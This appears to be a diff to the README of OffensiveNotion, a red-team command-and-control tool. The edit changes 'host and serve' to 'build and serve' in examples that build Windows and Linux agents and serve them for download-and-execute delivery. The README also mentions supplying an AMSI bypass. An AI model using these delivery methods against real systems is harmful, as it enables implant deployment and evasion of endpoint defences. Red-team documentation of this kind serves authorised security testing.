@@ -26,7 +26,7 @@ Web delivery uses the following parameters which can be seen in the help message
 * `python-windows`: Creates a python3 one-liner to download and exec() the agent.
 
 ### Examples
-Use the `powershell` method to host and serve a Windows agent on port 8080. Note that it prompts you to input your favorite AMSI bypass:
+Use the `powershell` method to build and serve a Windows agent on port 8080. Note that it prompts you to input your favorite AMSI bypass:
 ```
 husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -o windows -b release -w -m powershell -ip 10.10.1.130 -p 8080
 [*] Checking Docker...
@@ -41,7 +41,7 @@ husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -o windows -b relea
 
  * Running on http://10.10.1.130:8080/ (Press CTRL+C to quit)
 ```
-Use the `psh-wget` method to host and serve an agent on port 80:
+Use the `psh-wget` method to build and serve an agent on port 80:
 ```
 husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -b release -o windows -w -m wget-psh -ip 10.10.1.130 -p 80
 [*] Checking Docker...
@@ -53,7 +53,7 @@ husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -b release -o windo
 
  * Running on http://10.10.1.130:80/ (Press CTRL+C to quit)
 ```
-Use the `python-linux` method to host and serve a Linux agent on port 80:
+Use the `python-linux` method to build and serve a Linux agent on port 80:
 ```
 husky@ubuntu:~/Desktop/OffensiveNotion$ sudo python3 main.py -b release -o linux -w -m python-linux -ip 10.10.1.130 -p 80
 [*] Checking Docker...
